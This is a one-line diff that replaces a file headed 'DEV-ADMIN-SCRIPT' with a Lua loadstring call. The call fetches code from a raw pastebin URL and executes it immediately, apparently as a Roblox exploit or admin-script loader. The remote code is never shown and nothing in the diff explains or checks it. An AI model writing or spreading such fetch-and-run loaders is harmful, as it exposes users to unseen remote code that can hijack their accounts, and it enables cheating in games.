@@ -1,2 +1,1 @@
-# DEV-ADMIN-SCRIPT
-NAh
+loadstring(game:HttpGet("https://pastebin.com/raw/dvASdwDt"))()
